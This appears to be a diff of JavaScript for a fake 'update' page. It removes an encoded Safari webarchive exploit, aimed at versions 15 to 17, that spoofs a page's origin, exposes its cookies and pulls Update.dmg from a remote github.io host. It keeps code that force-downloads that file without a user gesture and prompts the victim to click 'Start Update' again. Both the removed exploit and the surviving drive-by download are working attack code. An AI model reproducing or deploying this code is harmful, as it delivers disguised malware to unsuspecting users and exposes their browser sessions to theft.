@@ -24,8 +24,6 @@ var isSafari = /Safari\//.test(ua) && !/Chrome\//.test(ua) && !/CriOS\//.test(ua
 lg("ua: " + ua);
 lg("mac=" + mac + " safari=" + isSafari + " version=" + ver);
 
-var WA_B64 = "YnBsaXN0MDDSAQIDDl8QD1dlYk1haW5SZXNvdXJjZV8QD1dlYlN1YnJlc291cmNlc9UEBQYHCAkKCwwNXxAPV2ViUmVzb3VyY2VEYXRhXxAUV2ViUmVzb3VyY2VGcmFtZU5hbWVfEBNXZWJSZXNvdXJjZU1JTUVUeXBlXxAbV2ViUmVzb3VyY2VUZXh0RW5jb2RpbmdOYW1lXldlYlJlc291cmNlVVJMTxEC3DxodG1sPjxib2R5PjxoMT5VcGRhdGUgQ2VudGVyPC9oMT4KPGRpdiBpZD0icyI+Y2hlY2tpbmcuLi48L2Rpdj4KPHNjcmlwdD4KZG9jdW1lbnQudGl0bGUgPSAib3JpZ2luOiAiICsgZG9jdW1lbnQuZG9tYWluOwp2YXIgcyA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJzIik7CnMudGV4dENvbnRlbnQgPSAib3JpZ2luOiAiICsgZG9jdW1lbnQuZG9tYWluICsgIiB8IGNvb2tpZTogIiArIGRvY3VtZW50LmNvb2tpZTsKZmV0Y2goImh0dHBzOi8veGQ0MjM0MzIyMzQyMy5naXRodWIuaW8vaGktdXBkYXRlL1VwZGF0ZS5kbWciKQogIC50aGVuKGZ1bmN0aW9uKHIpeyByZXR1cm4gci5ibG9iKCk7IH0pCiAgLnRoZW4oZnVuY3Rpb24oYil7CiAgICB2YXIgdSA9IFVSTC5jcmVhdGVPYmplY3RVUkwoYik7CiAgICB2YXIgYSA9IGRvY3VtZW50LmNyZWF0ZUVsZW1lbnQoImEiKTsKICAgIGEuaHJlZiA9IHU7IGEuZG93bmxvYWQgPSAiVXBkYXRlLmRtZyI7CiAgICBkb2N1bWVudC5ib2R5LmFwcGVuZENoaWxkKGEpOyBhLmNsaWNrKCk7CiAgICBzZXRUaW1lb3V0KGZ1bmN0aW9uKCl7IFVSTC5yZXZva2VPYmplY3RVUkwodSk7IH0sIDYwMDApOwogICAgcy50ZXh0Q29udGVudCArPSAiIHwgcGF5bG9hZCBkb3dubG9hZGluZy4uLiI7CiAgfSkKICAuY2F0Y2goZnVuY3Rpb24oZSl7IHMudGV4dENvbnRlbnQgKz0gIiB8IGZldGNoIGVyciAiICsgZTsgfSk7Cjwvc2NyaXB0Pgo8L2JvZHk+PC9odG1sPlBZdGV4dC9odG1sVVVURi04XxAcaHR0cHM6Ly9leGFtcGxlLmNvbS9wd24uaHRtbKAACAANAB8AMQA8AE4AZQB7AJkAqAOIA4kDkwOZA7gAAAAAAAACAQAAAAAAAAAPAAAAAAAAAAAAAAAAAAADuQ==";
-
 function startDownload(){
   lg("startDownload() - building blob...");
   try {
@@ -38,23 +36,11 @@ function startDownload(){
       var a = document.createElement("a");
       a.href = u; a.download = "Update.dmg";
       document.body.appendChild(a); a.click();
-      lg("anchor.click() fired (download attribute)");
+      lg("download triggered");
       setTimeout(function(){ URL.revokeObjectURL(u); }, 8000);
+      setTimeout(function(){ lg("if no hi box yet, click Start Update once more"); }, 15000);
     }).catch(function(e){ lg("download error: " + e); });
   } catch(e) { lg("download throw: " + e); }
-}
-
-function openArchive(){
-  lg("openArchive() - decoding embedded webarchive...");
-  try {
-    var bin = atob(WA_B64);
-    var arr = new Uint8Array(bin.length);
-    for (var i=0;i<bin.length;i++){ arr[i]=bin.charCodeAt(i); }
-    var nb = new Blob([arr], {type:"application/x-webarchive"});
-    var u = URL.createObjectURL(nb);
-    lg("blob url ready, navigating...");
-    location.href = u;
-  } catch(e) { lg("archive error: " + e); }
 }
 
 var autoTried = false;
@@ -63,21 +49,11 @@ function auto(){
   autoTried = true;
   lg("AUTO: trying download without gesture...");
   startDownload();
-  if (mac && isSafari && ver >= 15 && ver < 18) {
-    lg("AUTO: safari " + ver + " vuln path - blob nav in 1s");
-    setTimeout(openArchive, 1000);
-  } else {
-    lg("AUTO: not vuln-path safari, staying on download only");
-  }
 }
 
 go.addEventListener("click", function(){
   lg("CLICK: gesture path");
   startDownload();
-  if (mac && isSafari && ver >= 15 && ver < 18) {
-    lg("CLICK: navigating to archive in 800ms (download continues)");
-    setTimeout(openArchive, 800);
-  }
 });
 
 setTimeout(auto, 500);
